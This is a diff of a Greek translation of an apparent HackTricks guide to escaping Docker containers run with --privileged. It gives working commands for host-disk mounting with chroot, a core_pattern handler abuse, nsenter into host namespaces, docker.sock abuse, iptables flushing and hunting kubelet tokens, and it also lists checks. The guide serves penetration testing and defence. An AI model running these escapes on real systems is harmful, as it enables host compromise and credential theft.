@@ -1,38 +1,39 @@
-# Απόδραση από `--privileged` Containers
+# <span class="translation-source-anchor" id="escaping-from---privileged-containers"></span>Διαφυγή από κοντέινερ `--privileged`
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Επισκόπηση
+## <span class="translation-source-anchor" id="overview"></span>Επισκόπηση
 
-Ένα container που ξεκινά με `--privileged` δεν είναι το ίδιο με ένα κανονικό container που διαθέτει μία ή δύο επιπλέον permissions. Στην πράξη, το `--privileged` αφαιρεί ή αποδυναμώνει αρκετές από τις προεπιλεγμένες runtime protections που κανονικά κρατούν το workload μακριά από επικίνδυνους host resources. Το ακριβές αποτέλεσμα εξακολουθεί να εξαρτάται από το runtime και τον host, αλλά για το Docker το συνηθισμένο αποτέλεσμα είναι:
+Ένα κοντέινερ που εκκινείται με `--privileged` δεν είναι το ίδιο με ένα κανονικό κοντέινερ στο οποίο έχουν προστεθεί μία ή δύο επιπλέον άδειες. Στην πράξη, το `--privileged` αφαιρεί ή αποδυναμώνει αρκετές από τις προεπιλεγμένες προστασίες του περιβάλλοντος εκτέλεσης, οι οποίες συνήθως κρατούν το φορτίο εργασίας μακριά από επικίνδυνους πόρους του κεντρικού υπολογιστή. Το ακριβές αποτέλεσμα εξακολουθεί να εξαρτάται από το περιβάλλον εκτέλεσης και τον κεντρικό υπολογιστή, αλλά στο Docker το συνηθισμένο αποτέλεσμα είναι το εξής:
 
-- παραχωρούνται όλα τα capabilities
-- καταργούνται οι περιορισμοί του device cgroup
-- πολλά kernel filesystems παύουν να προσαρτώνται ως read-only
-- εξαφανίζονται τα default masked procfs paths
-- απενεργοποιείται το seccomp filtering
-- απενεργοποιείται το AppArmor confinement
-- απενεργοποιείται το SELinux isolation ή αντικαθίσταται από ένα πολύ ευρύτερο label
+- χορηγούνται όλες οι δυνατότητες
+- καταργούνται οι περιορισμοί του cgroup συσκευών
+- πολλά συστήματα αρχείων του πυρήνα παύουν να προσαρτώνται μόνο για ανάγνωση
+- εξαφανίζονται οι προεπιλεγμένες διαδρομές procfs που έχουν καλυφθεί
+- απενεργοποιείται το φιλτράρισμα seccomp
+- απενεργοποιείται ο περιορισμός του AppArmor
+- απενεργοποιείται η απομόνωση SELinux ή αντικαθίσταται από μια πολύ ευρύτερη ετικέτα
 
-Η σημαντική συνέπεια είναι ότι ένα privileged container συνήθως **δεν** χρειάζεται ένα subtle kernel exploit. Σε πολλές περιπτώσεις μπορεί απλώς να αλληλεπιδράσει απευθείας με host devices, host-facing kernel filesystems ή runtime interfaces και στη συνέχεια να κάνει pivot σε host shell.
+Η σημαντική συνέπεια είναι ότι ένα προνομιούχο κοντέινερ συνήθως **δεν** χρειάζεται κάποια περίπλοκη ευπάθεια του πυρήνα. Σε πολλές περιπτώσεις μπορεί απλώς να αλληλεπιδράσει απευθείας με συσκευές του κεντρικού υπολογιστή, συστήματα αρχείων του πυρήνα που σχετίζονται με τον κεντρικό υπολογιστή ή διεπαφές του περιβάλλοντος εκτέλεσης και, στη συνέχεια, να μεταβεί σε ένα κέλυφος του κεντρικού υπολογιστή.
 
-## Τι Δεν Αλλάζει Αυτόματα το `--privileged`
+## <span class="translation-source-anchor" id="what---privileged-does-not-automatically-change"></span>Τι δεν αλλάζει αυτόματα το `--privileged`
 
-Το `--privileged` **δεν** κάνει αυτόματα join στα host PID, network, IPC ή UTS namespaces. Ένα privileged container μπορεί να εξακολουθεί να διαθέτει private namespaces. Αυτό σημαίνει ότι ορισμένα escape chains απαιτούν μια επιπλέον συνθήκη, όπως:
+Το `--privileged` **δεν** συνδέει αυτόματα το κοντέινερ με τους χώρους ονομάτων PID, δικτύου, IPC ή UTS του κεντρικού υπολογιστή. Ένα προνομιούχο κοντέινερ μπορεί να εξακολουθεί να έχει ιδιωτικούς χώρους ονομάτων. Αυτό σημαίνει ότι ορισμένες αλυσίδες διαφυγής απαιτούν μια πρόσθετη συνθήκη, όπως:
 
-- ένα host bind mount
-- host PID sharing
-- host networking
-- visible host devices
-- writable proc/sys interfaces
+- μια προσάρτηση bind του κεντρικού υπολογιστή
+- κοινή χρήση PID με τον κεντρικό υπολογιστή
+- δικτύωση μέσω του κεντρικού υπολογιστή
+- ορατές συσκευές του κεντρικού υπολογιστή
+- εγγράψιμες διεπαφές proc/sys
 
-Αυτές οι συνθήκες είναι συχνά εύκολο να ικανοποιηθούν σε πραγματικές misconfigurations, αλλά είναι εννοιολογικά ξεχωριστές από το ίδιο το `--privileged`.
+Αυτές οι συνθήκες συχνά ικανοποιούνται εύκολα σε πραγματικές εσφαλμένες ρυθμίσεις, αλλά εννοιολογικά είναι διαφορετικές από το ίδιο το `--privileged`.
 
-## Escape Paths
+## <span class="translation-source-anchor" id="escape-paths"></span>Διαδρομές διαφυγής
 
-### 1. Mount του Host Disk Μέσω Exposed Devices
+### <span class="translation-source-anchor" id="1-mount-the-host-disk-through-exposed-devices"></span>1. Προσάρτηση του δίσκου του κεντρικού υπολογιστή μέσω εκτεθειμένων συσκευών
 
-Ένα privileged container συνήθως βλέπει πολύ περισσότερα device nodes κάτω από το `/dev`. Αν το host block device είναι visible, η απλούστερη απόδραση είναι να το κάνει mount και να εκτελέσει `chroot` στο host filesystem:
+Ένα προνομιούχο κοντέινερ συνήθως βλέπει πολύ περισσότερους κόμβους συσκευών κάτω από το `/dev`. Αν είναι ορατή η συσκευή μπλοκ του κεντρικού υπολογιστή, η απλούστερη διαφυγή είναι να την προσαρτήσετε και να εκτελέσετε `chroot` στο σύστημα αρχείων του κεντρικού υπολογιστή:
+
 ```bash
 ls -l /dev/sd* /dev/vd* /dev/nvme* 2>/dev/null
 mkdir -p /mnt/hostdisk
@@ -40,22 +41,27 @@ mount /dev/sda1 /mnt/hostdisk 2>/dev/null || mount /dev/vda1 /mnt/hostdisk 2>/de
 ls -la /mnt/hostdisk
 chroot /mnt/hostdisk /bin/bash 2>/dev/null
 ```
-Αν το root partition δεν είναι προφανές, κάντε πρώτα enumerate τη διάταξη των block devices:
+
+Αν το ριζικό διαμέρισμα δεν είναι προφανές, απαριθμήστε πρώτα τη διάταξη των block συσκευών:
+
 ```bash
 fdisk -l 2>/dev/null
 blkid 2>/dev/null
 debugfs /dev/sda1 2>/dev/null
 ```
-Αν η πρακτική προσέγγιση είναι να τοποθετήσετε έναν `setuid` helper σε ένα writable host mount αντί να χρησιμοποιήσετε `chroot`, θυμηθείτε ότι δεν υποστηρίζουν όλα τα filesystem το bit `setuid`. Ένας γρήγορος host-side έλεγχος δυνατοτήτων είναι:
+
+Αν η πρακτική λύση είναι να τοποθετήσετε ένα βοηθητικό πρόγραμμα setuid σε ένα εγγράψιμο σημείο προσάρτησης του κεντρικού συστήματος αντί να χρησιμοποιήσετε το `chroot`, θυμηθείτε ότι δεν υποστηρίζουν όλα τα συστήματα αρχείων το bit setuid. Ένας γρήγορος έλεγχος δυνατοτήτων από την πλευρά του κεντρικού συστήματος είναι:
+
 ```bash
 mount | grep -v "nosuid"
 ```
-Αυτό είναι χρήσιμο επειδή οι εγγράψιμες διαδρομές σε filesystems `nosuid` έχουν πολύ μικρότερο ενδιαφέρον για κλασικές ροές εργασίας τύπου «τοποθέτησε ένα setuid shell και εκτέλεσέ το αργότερα».
 
-Οι εξασθενημένες προστασίες που γίνονται αντικείμενο εκμετάλλευσης εδώ είναι:
+Αυτό είναι χρήσιμο, επειδή οι εγγράψιμες διαδρομές σε συστήματα αρχείων `nosuid` είναι πολύ λιγότερο ενδιαφέρουσες για κλασικές ροές εργασίας τύπου «απόθεσε ένα κέλυφος setuid και εκτέλεσέ το αργότερα».
+
+Οι εξασθενημένες προστασίες που αξιοποιούνται εδώ είναι:
 
 - πλήρης έκθεση συσκευών
-- ευρείες capabilities, ειδικά η `CAP_SYS_ADMIN`
+- ευρείες δυνατότητες, ιδίως η `CAP_SYS_ADMIN`
 
 Σχετικές σελίδες:
 
@@ -67,25 +73,29 @@ protections/capabilities.md
 protections/namespaces/mount-namespace.md
 {{#endref}}
 
-### 2. Κάνε Mount Ή Επαναχρησιμοποίησε Ένα Host Bind Mount Και Χρησιμοποίησε `chroot`
+### <span class="translation-source-anchor" id="2-mount-or-reuse-a-host-bind-mount-and-chroot"></span>2. Προσάρτηση ή επαναχρησιμοποίηση ενός bind mount του κεντρικού συστήματος και `chroot`
 
-Αν το root filesystem του host είναι ήδη mounted μέσα στο container ή αν το container μπορεί να δημιουργήσει τα απαραίτητα mounts επειδή είναι privileged, ένα shell του host απέχει συχνά μόλις ένα `chroot`:
+Αν το ριζικό σύστημα αρχείων του κεντρικού συστήματος είναι ήδη προσαρτημένο μέσα στο κοντέινερ ή αν το κοντέινερ μπορεί να δημιουργήσει τις απαραίτητες προσαρτήσεις επειδή εκτελείται με προνόμια, τότε ένα κέλυφος του κεντρικού συστήματος απέχει συχνά μόλις ένα `chroot`:
+
 ```bash
 mount | grep -E ' /host| /mnt| /rootfs'
 ls -la /host 2>/dev/null
 chroot /host /bin/bash 2>/dev/null || /host/bin/bash -p
 ```
-Αν δεν υπάρχει bind mount του host root, αλλά το storage του host είναι προσβάσιμο, δημιουργήστε ένα:
+
+Αν δεν υπάρχει bind mount της ρίζας του κεντρικού συστήματος, αλλά ο χώρος αποθήκευσης του κεντρικού συστήματος είναι προσβάσιμος, δημιουργήστε ένα:
+
 ```bash
 mkdir -p /tmp/host
 mount --bind / /tmp/host
 chroot /tmp/host /bin/bash 2>/dev/null
 ```
-Αυτή η διαδρομή εκμεταλλεύεται:
 
-- αποδυναμωμένους mount περιορισμούς
-- πλήρεις capabilities
-- έλλειψη MAC confinement
+Αυτή η μέθοδος εκμεταλλεύεται:
+
+- χαλαρούς περιορισμούς προσάρτησης
+- πλήρεις δυνατότητες
+- έλλειψη περιορισμού MAC
 
 Σχετικές σελίδες:
 
@@ -105,11 +115,12 @@ protections/apparmor.md
 protections/selinux.md
 {{#endref}}
 
-### 3. Εκμετάλλευση εγγράψιμων `/proc/sys` ή `/sys`
+### <span class="translation-source-anchor" id="3-abuse-writable-procsys-or-sys"></span>3. Εκμετάλλευση εγγράψιμου `/proc/sys` ή `/sys`
 
-Μία από τις σημαντικές συνέπειες του `--privileged` είναι ότι οι protections των procfs και sysfs γίνονται πολύ πιο αδύναμες. Αυτό μπορεί να εκθέσει kernel interfaces που απευθύνονται στο host και κανονικά είναι masked ή mounted ως read-only.
+Μία από τις σημαντικότερες συνέπειες του `--privileged` είναι ότι οι προστασίες των procfs και sysfs εξασθενούν σημαντικά. Αυτό μπορεί να εκθέσει διεπαφές του πυρήνα που αφορούν το κεντρικό σύστημα και κανονικά είναι καλυμμένες ή προσαρτημένες μόνο για ανάγνωση.
 
-Ένα κλασικό παράδειγμα είναι το `core_pattern`:<sup>[[1]](#references)</sup>
+Κλασικό παράδειγμα είναι το `core_pattern`:<sup>[[1]](#references)</sup>
+
 ```bash
 [ -w /proc/sys/kernel/core_pattern ] || exit 1
 overlay=$(mount | sed -n 's/.*upperdir=\([^,]*\).*/\1/p' | head -n1)
@@ -122,26 +133,29 @@ chmod +x /shell.sh
 echo "|$overlay/shell.sh" > /proc/sys/kernel/core_pattern
 cat <<'EOF' > /tmp/crash.c
 int main(void) {
-char buf[1];
-for (int i = 0; i < 100; i++) buf[i] = 1;
-return 0;
+  char buf[1];
+  for (int i = 0; i < 100; i++) buf[i] = 1;
+  return 0;
 }
 EOF
 gcc /tmp/crash.c -o /tmp/crash
 /tmp/crash
 ls -l /tmp/rootsh
 ```
+
 Άλλες διαδρομές υψηλής αξίας περιλαμβάνουν:
+
 ```bash
 cat /proc/sys/kernel/modprobe 2>/dev/null
 cat /proc/sys/fs/binfmt_misc/status 2>/dev/null
 find /proc/sys -maxdepth 3 -writable 2>/dev/null | head -n 50
 find /sys -maxdepth 4 -writable 2>/dev/null | head -n 50
 ```
-Αυτή η τεχνική εκμεταλλεύεται:
 
-- μη masked paths
-- μη read-only system paths
+Αυτή η μέθοδος εκμεταλλεύεται:
+
+- διαδρομές που δεν είναι καλυμμένες
+- διαδρομές συστήματος που δεν είναι προσαρτημένες μόνο για ανάγνωση
 
 Σχετικές σελίδες:
 
@@ -153,25 +167,29 @@ protections/masked-paths.md
 protections/read-only-paths.md
 {{#endref}}
 
-### 4. Χρήση Full Capabilities Για Mount- Ή Namespace-Based Escape
+### <span class="translation-source-anchor" id="4-use-full-capabilities-for-mount--or-namespace-based-escape"></span>4. Χρήση πλήρων δυνατοτήτων για διαφυγή μέσω προσάρτησης ή χώρων ονομάτων
 
-Ένα privileged container λαμβάνει τα capabilities που συνήθως αφαιρούνται από τα standard containers, συμπεριλαμβανομένων των `CAP_SYS_ADMIN`, `CAP_SYS_PTRACE`, `CAP_SYS_MODULE`, `CAP_NET_ADMIN` και πολλών άλλων. Αυτό συχνά αρκεί για τη μετατροπή ενός local foothold σε escape από το host, μόλις υπάρχει άλλη exposed επιφάνεια.
+Ένα προνομιούχο κοντέινερ αποκτά τις δυνατότητες που συνήθως αφαιρούνται από τα τυπικά κοντέινερ, όπως `CAP_SYS_ADMIN`, `CAP_SYS_PTRACE`, `CAP_SYS_MODULE`, `CAP_NET_ADMIN` και πολλές άλλες. Αυτό συχνά αρκεί για να μετατρέψει μια αρχική πρόσβαση στο σύστημα σε διαφυγή από τον host, μόλις υπάρχει διαθέσιμη κάποια άλλη επιφάνεια επίθεσης.
 
-Ένα απλό παράδειγμα είναι η προσάρτηση επιπλέον filesystems και η χρήση namespace entry:
+Ένα απλό παράδειγμα είναι η προσάρτηση πρόσθετων συστημάτων αρχείων και η είσοδος σε namespace:
+
 ```bash
 capsh --print | grep cap_sys_admin
 which nsenter
 nsenter -t 1 -m -u -n -i -p sh 2>/dev/null || echo "host namespace entry blocked"
 ```
-Αν το host PID είναι επίσης κοινόχρηστο, το βήμα γίνεται ακόμη συντομότερο:
+
+Αν γίνεται κοινή χρήση και του PID του host, το βήμα γίνεται ακόμη συντομότερο:
+
 ```bash
 ps -ef | head -n 50
 nsenter -t 1 -m -u -n -i -p /bin/bash
 ```
-Αυτή η διαδρομή καταχράται:
 
-- το προεπιλεγμένο privileged capability set
-- το προαιρετικό host PID sharing
+Αυτή η διαδρομή εκμεταλλεύεται:
+
+- το προεπιλεγμένο σύνολο δυνατοτήτων του προνομιούχου κοντέινερ
+- την προαιρετική κοινή χρήση του PID του host
 
 Σχετικές σελίδες:
 
@@ -183,21 +201,25 @@ protections/capabilities.md
 protections/namespaces/pid-namespace.md
 {{#endref}}
 
-### 5. Διαφυγή Μέσω Runtime Sockets
+### <span class="translation-source-anchor" id="5-escape-through-runtime-sockets"></span>5. Διαφυγή μέσω socket του runtime
 
-Ένα privileged container συχνά καταλήγει να έχει ορατά στοιχεία ή sockets του host runtime. Αν ένα Docker, containerd ή CRI-O socket είναι προσβάσιμο, η απλούστερη προσέγγιση είναι συχνά η χρήση του runtime API για την εκκίνηση ενός δεύτερου container με πρόσβαση στον host:
+Ένα προνομιούχο κοντέινερ συχνά έχει ορατά δεδομένα κατάστασης ή socket του runtime του host. Αν είναι προσβάσιμο ένα socket του Docker, του containerd ή του CRI-O, η απλούστερη προσέγγιση είναι συχνά η χρήση του API του runtime για την εκκίνηση ενός δεύτερου κοντέινερ με πρόσβαση στον host:
+
 ```bash
 find / -maxdepth 3 \( -name docker.sock -o -name containerd.sock -o -name crio.sock \) 2>/dev/null
 docker -H unix:///var/run/docker.sock run --rm -it -v /:/mnt ubuntu chroot /mnt bash 2>/dev/null
 ```
+
 Για το containerd:
+
 ```bash
 ctr --address /run/containerd/containerd.sock images ls 2>/dev/null
 ```
-Αυτό το path εκμεταλλεύεται:
 
-- privileged runtime exposure
-- host bind mounts που δημιουργούνται μέσω του ίδιου του runtime
+Αυτή η διαδρομή εκμεταλλεύεται:
+
+- την έκθεση του προνομιούχου runtime
+- προσαρτήσεις bind στον host που δημιουργούνται μέσω του ίδιου του runtime
 
 Σχετικές σελίδες:
 
@@ -209,9 +231,10 @@ protections/namespaces/mount-namespace.md
 runtime-api-and-daemon-exposure.md
 {{#endref}}
 
-### 6. Αφαίρεση των Παρενεργειών της Απομόνωσης Δικτύου
+### <span class="translation-source-anchor" id="6-remove-network-isolation-side-effects"></span>6. Άρση των παρενεργειών της απομόνωσης δικτύου
 
-Το `--privileged` από μόνο του δεν εντάσσει το container στο host network namespace, αλλά αν το container διαθέτει επίσης `--network=host` ή άλλη πρόσβαση στο host network, ολόκληρο το network stack γίνεται τροποποιήσιμο:
+Το `--privileged` δεν εντάσσει από μόνο του το κοντέινερ στο namespace δικτύου του host, αλλά αν το κοντέινερ έχει επίσης `--network=host` ή άλλη πρόσβαση στο δίκτυο του host, ολόκληρη η στοίβα δικτύου μπορεί να τροποποιηθεί:
+
 ```bash
 capsh --print | grep cap_net_admin
 ip addr
@@ -220,7 +243,8 @@ iptables -S 2>/dev/null || nft list ruleset 2>/dev/null
 ip link set lo down 2>/dev/null
 iptables -F 2>/dev/null
 ```
-Αυτό δεν είναι πάντα ένα άμεσο host shell, αλλά μπορεί να οδηγήσει σε denial of service, traffic interception ή πρόσβαση σε loopback-only management services.
+
+Αυτό δεν οδηγεί πάντα απευθείας σε κέλυφος στον host, αλλά μπορεί να προκαλέσει άρνηση υπηρεσίας, υποκλοπή κίνησης ή πρόσβαση σε υπηρεσίες διαχείρισης που είναι διαθέσιμες μόνο μέσω loopback.
 
 Σχετικές σελίδες:
 
@@ -232,15 +256,17 @@ protections/capabilities.md
 protections/namespaces/network-namespace.md
 {{#endref}}
 
-### 7. Ανάγνωση Host Secrets και Runtime State
+### <span class="translation-source-anchor" id="7-read-host-secrets-and-runtime-state"></span>7. Ανάγνωση μυστικών του host και δεδομένων κατάστασης του runtime
 
-Ακόμη και όταν ένα clean shell escape δεν είναι άμεσα εφικτό, τα privileged containers συχνά έχουν αρκετή πρόσβαση για την ανάγνωση host secrets, κατάστασης του kubelet, runtime metadata και filesystems γειτονικών containers:
+Ακόμη κι όταν δεν είναι άμεσα εφικτή μια καθαρή διαφυγή σε κέλυφος, τα προνομιούχα κοντέινερ συχνά έχουν αρκετή πρόσβαση ώστε να διαβάσουν μυστικά του host, την κατάσταση του kubelet, μεταδεδομένα του runtime και συστήματα αρχείων γειτονικών κοντέινερ:
+
 ```bash
 find /var/lib /run /var/run -maxdepth 3 -type f 2>/dev/null | head -n 100
 find /var/lib/kubelet -type f -name token 2>/dev/null | head -n 20
 find /var/lib/containerd -type f 2>/dev/null | head -n 50
 ```
-Αν το `/var` είναι mounted από το host ή οι runtime directories είναι ορατοί, αυτό μπορεί να αρκεί για lateral movement ή κλοπή cloud/Kubernetes credentials ακόμη και πριν αποκτηθεί shell στο host.
+
+Αν το `/var` είναι προσαρτημένο από τον host ή οι κατάλογοι του runtime είναι ορατοί, αυτό μπορεί να αρκεί για πλευρική μετακίνηση ή κλοπή διαπιστευτηρίων cloud/Kubernetes, ακόμη και πριν αποκτηθεί κέλυφος στον host.
 
 Σχετικές σελίδες:
 
@@ -252,9 +278,10 @@ protections/namespaces/mount-namespace.md
 sensitive-host-mounts.md
 {{#endref}}
 
-## Έλεγχοι
+## <span class="translation-source-anchor" id="checks"></span>Έλεγχοι
 
-Σκοπός των παρακάτω commands είναι να επιβεβαιωθεί ποιες privileged-container escape families είναι άμεσα εφικτές.
+Σκοπός των παρακάτω εντολών είναι να επιβεβαιώσουν ποιες κατηγορίες διαφυγής από προνομιούχα κοντέινερ είναι άμεσα εφικτές.
+
 ```bash
 capsh --print                                    # Confirm the expanded capability set
 mount | grep -E '/proc|/sys| /host| /mnt'        # Check for dangerous kernel filesystems and host binds
@@ -263,17 +290,18 @@ grep Seccomp /proc/self/status                   # Confirm seccomp is disabled
 cat /proc/self/attr/current 2>/dev/null          # Check whether AppArmor/SELinux confinement is gone
 find / -maxdepth 3 -name '*.sock' 2>/dev/null    # Look for runtime sockets
 ```
-Τι είναι ενδιαφέρον εδώ:
 
-- ένα πλήρες σύνολο capabilities, ειδικά το `CAP_SYS_ADMIN`
-- writable έκθεση των proc/sys
-- ορατές συσκευές του host
-- απουσία seccomp και MAC confinement
-- runtime sockets ή bind mounts του root του host
+Τι έχει ενδιαφέρον εδώ:
 
-Οποιοδήποτε από αυτά μπορεί να είναι αρκετό για post-exploitation. Αρκετά από αυτά μαζί συνήθως σημαίνουν ότι το container απέχει λειτουργικά μία ή δύο εντολές από την παραβίαση του host.
+- ένα πλήρες σύνολο δυνατοτήτων, ειδικά η `CAP_SYS_ADMIN`
+- εγγράψιμη έκθεση του proc/sys
+- ορατές συσκευές του κεντρικού υπολογιστή
+- απουσία περιορισμών seccomp και MAC
+- υποδοχές χρόνου εκτέλεσης ή προσαρτημένα σημεία bind του ριζικού καταλόγου του host
 
-## Σχετικές σελίδες
+Οποιοδήποτε από αυτά μπορεί να αρκεί για εκμετάλλευση μετά την αρχική παραβίαση. Πολλά μαζί συνήθως σημαίνουν ότι το κοντέινερ απέχει λειτουργικά μία ή δύο εντολές από την παραβίαση του κεντρικού υπολογιστή.
+
+## <span class="translation-source-anchor" id="related-pages"></span>Σχετικές σελίδες
 
 {{#ref}}
 protections/capabilities.md
@@ -311,8 +339,8 @@ protections/namespaces/pid-namespace.md
 protections/namespaces/network-namespace.md
 {{#endref}}
 
-## Αναφορές
+## <span class="translation-source-anchor" id="references"></span>Πηγές
 
-- [1] [Escaping privileged containers for fun](https://pwning.systems/posts/escaping-containers-for-fun/)
+- [1] [Απόδραση από προνομιούχα κοντέινερ για πλάκα](https://pwning.systems/posts/escaping-containers-for-fun/)
 
 {{#include ../../../banners/hacktricks-training.md}}
